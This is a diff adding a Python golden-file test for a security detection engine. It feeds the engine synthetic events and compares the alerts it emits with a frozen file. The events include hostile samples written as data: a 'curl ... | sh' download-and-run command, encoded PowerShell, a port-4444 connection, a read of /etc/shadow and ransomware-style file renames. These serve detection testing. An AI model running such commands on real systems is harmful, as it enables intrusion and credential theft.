@@ -1,0 +1,65 @@
+"""WI-PL-01 characterization test: a fixed event corpus goes through the REAL DetectionEngine.run_once and the alerts it emits are compared with a
+frozen golden file. It exists so the run_once loop can be split into stages without changing a single output. Regenerate the golden file only
+for an intended detection change:  GOLDEN_UPDATE=1 python3 detection/test_engine_golden.py"""
+import os, sys, json, logging, tempfile
+
+HERE = os.path.dirname(os.path.abspath(__file__))
+ROOT = os.path.dirname(HERE)
+GOLDEN = os.path.join(HERE, "golden", "engine_corpus_v1.json")
+os.environ.update({"GHOST_INTERNAL_SECRET": "test-only", "GHOST_REDIS_HOST": "127.0.0.1", "GHOST_EVENT_SOURCE": "http",
+                   "GHOST_STATE_DIR": tempfile.mkdtemp(prefix="eng_golden_")})
+sys.path[:0] = [ROOT, HERE, os.path.join(ROOT, "pipeline")]
+logging.disable(logging.CRITICAL)
+from detection import engine as E   # noqa: E402
+
+T0 = 1790000000
+
+
+def ev(i, **k):
+    d = {"id": "e%03d" % i, "pid": 1000 + i, "ppid": 1, "comm": "bash", "type": "exec", "machine_id": "vm-a", "tenant_id": "t1",
+         "ts": T0 + i, "args": "ls -la", "path": "/usr/bin/ls", "uid": 1000, "boot_id": "b1"}
+    d.update(k)
+    return d
+
+
+def corpus():
+    c = [ev(1), ev(2, comm="powershell.exe", type="process_exec", args="-enc SQBFAFgA", ppid=999),
+         ev(3, comm="wmic.exe", type="process_exec", pid=3000, ppid=1),
+         ev(4, comm="powershell.exe", type="process_exec", pid=3001, ppid=3000),
+         ev(5, comm="curl", args="curl http://203.0.113.9/x.sh | sh"),
+         ev(6, comm="python3", type="connect", daddr="192.0.2.1", dport=4444, args=""),
+         ev(7, comm="python3", type="connect", daddr="192.0.2.1", dport=8080, args=""),
+         ev(8, comm="cat", type="open", file="/etc/shadow", path="/etc/shadow"),
+         ev(9, comm="bash", type="setuid", uid=0),
+         ev(10, comm="svchost.exe", type="process_exec", ppid=4242, path="C:/Users/Public/svchost.exe")]
+    for j in range(20):
+        c.append(ev(20 + j, comm="vim", type="file_write", file="/home/u/doc%d.txt" % j, path="/home/u/doc%d.txt" % j))
+    for j in range(12):
+        c.append(ev(50 + j, comm="encryptor", type="file_rename", file="/home/u/doc%d.txt.locked" % j, path="/home/u/doc%d.txt.locked" % j))
+    return c
+
+
+def run():
+    sent = []
+    E.send_to_pipeline = lambda d, h, p: sent.extend(d)
+    eng = E.DetectionEngine("http://x", 1, 100, "127.0.0.1", 1)
+    cor = corpus()
+    eng._fetch_new = lambda: cor
+    eng._fetch_supplemental = lambda: []
+    eng.run_once()
+    out = []
+    for d in sent:
+        out.append({"rule_id": d.rule_id, "severity": str(d.severity), "title": d.title, "confidence": d.confidence,
+                    "method": getattr(d, "detection_method", ""), "evidence_ids": sorted(str(x.get("id", "")) for x in (d.evidence or []) if isinstance(x, dict))})
+    return sorted(out, key=lambda r: json.dumps(r, sort_keys=True))
+
+
+if __name__ == "__main__":
+    got = run()
+    if os.environ.get("GOLDEN_UPDATE") == "1":
+        os.makedirs(os.path.dirname(GOLDEN), exist_ok=True)
+        json.dump(got, open(GOLDEN, "w"), indent=1, sort_keys=True); print("golden written:", len(got), "alerts")
+    else:
+        want = json.load(open(GOLDEN))
+        assert got == want, "engine output changed:\n got=%s\nwant=%s" % (json.dumps(got, indent=1, sort_keys=True), json.dumps(want, indent=1, sort_keys=True))
+        print("engine golden corpus: ok (%d alerts)" % len(got))
